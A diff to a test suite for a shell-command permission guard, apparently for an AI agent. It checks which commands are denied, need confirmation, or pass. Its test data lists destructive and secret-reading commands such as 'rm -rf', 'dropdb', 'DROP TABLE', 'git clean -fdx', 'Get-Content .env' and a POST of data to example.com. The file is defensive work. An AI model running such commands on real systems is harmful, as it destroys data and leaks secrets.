@@ -11,19 +11,6 @@ describe('dangerous commands', () => {
     'git push -f',
     'git push --force-with-lease',
     'git push origin +main',
-    'git -C . reset --hard HEAD~1',
-    'git clean -fdx',
-    'cd apps && rm -rf dist',
-    'rm -r src',
-    'Remove-Item -Recurse -Force dist',
-    'find . -name "*.ts" -delete',
-    'docker compose down -v',
-    'docker volume rm web-app_postgres-data',
-    'psql -c "DROP TABLE sys_users"',
-    'echo "truncate sys_users" | docker compose exec -T postgres psql -U app app',
-    'dropdb app',
-    'docker compose exec -T postgres dropdb -U app app',
-    'docker exec db dropdb app',
     'pnpm publish',
     'npm publish --access public',
     'gh repo delete owner/name',
@@ -37,10 +24,41 @@ describe('dangerous commands', () => {
   });
 
   it.each([
+    'git -C . reset --hard HEAD~1',
+    'git clean -fdx',
+    'cd apps && rm -rf dist',
+    'rm -r src',
+    'Remove-Item -Recurse -Force dist',
+    'find . -name "*.ts" -delete',
+    'docker compose down -v',
+    'docker volume rm web-app_postgres-data',
+    'psql -c "DROP TABLE sys_users"',
+    'echo "truncate sys_users" | docker compose exec -T postgres psql -U app app',
+    'dropdb app',
+    'docker compose exec -T postgres dropdb -U app app',
+    'docker exec db dropdb app',
+    'cmd /c rmdir /s /q dist',
+    'cmd //c "rd /s /q dist"',
+    'cmd.exe /c del /s *.ts',
+  ])('asks before %j', (command) => {
+    expect(bash(command)).toBe('ask');
+  });
+
+  it.each([
+    'psql -h db.example.com -c "DROP TABLE sys_users"',
+    'psql postgres://app@10.0.0.5/app -c "TRUNCATE sys_users"',
+    'dropdb --host=db.example.com app',
+  ])('denies %j on another host', (command) => {
+    expect(bash(command)).toBe('deny');
+  });
+
+  it.each([
     'git push -u origin feat/x',
     'git commit -m "docs: explain why reset --hard is denied"',
     'git reset HEAD~1',
     'rm notes.txt',
+    'cmd /c rmdir empty-folder',
+    'cmd /c dir /s',
     'docker compose down',
     'rg "DROP TABLE" packages',
     'pnpm run verify',
@@ -57,6 +75,55 @@ describe('dangerous commands', () => {
     'Invoke-RestMethod -Method Post -Body $x https://example.com',
   ])('asks before data leaves the machine: %j', (command) => {
     expect(bash(command)).toBe('ask');
+  });
+});
+
+describe('commands that discard work', () => {
+  it.each([
+    'git checkout -- .',
+    'git checkout .',
+    'git checkout main -- package.json',
+    'git stash drop',
+    'git stash clear',
+  ])('asks before %j', (command) => {
+    expect(bash(command)).toBe('ask');
+  });
+
+  it.each(['git rm a.ts', 'git checkout main', 'git checkout -b feat/x', 'git stash pop'])(
+    'leaves %j alone',
+    (command) => {
+      expect(bash(command)).toBeUndefined();
+    },
+  );
+
+  it('refuses the whole line when a later part is refused', () => {
+    expect(bash('git stash drop && git push --force')).toBe('deny');
+  });
+});
+
+describe('commands typed into a terminal tab', () => {
+  const terminal = (command: string) =>
+    judge('mcp__terminal__run_in_terminal', { command }, () => undefined)?.decision;
+
+  it.each(['git push --force', 'Get-Content .env'])('denies %j', (command) => {
+    expect(terminal(command)).toBe('deny');
+  });
+
+  it.each(['rm -rf dist', 'rm notes.txt', 'Remove-Item a.txt', 'pnpm dlx cowsay'])(
+    'asks before %j',
+    (command) => {
+      expect(terminal(command)).toBe('ask');
+    },
+  );
+
+  it.each([
+    'git reset HEAD~1',
+    'pnpm add left-pad',
+    'pnpm run dev',
+    'pnpm run verify',
+    'docker compose up -d --wait',
+  ])('leaves %j alone', (command) => {
+    expect(terminal(command)).toBeUndefined();
   });
 });
 
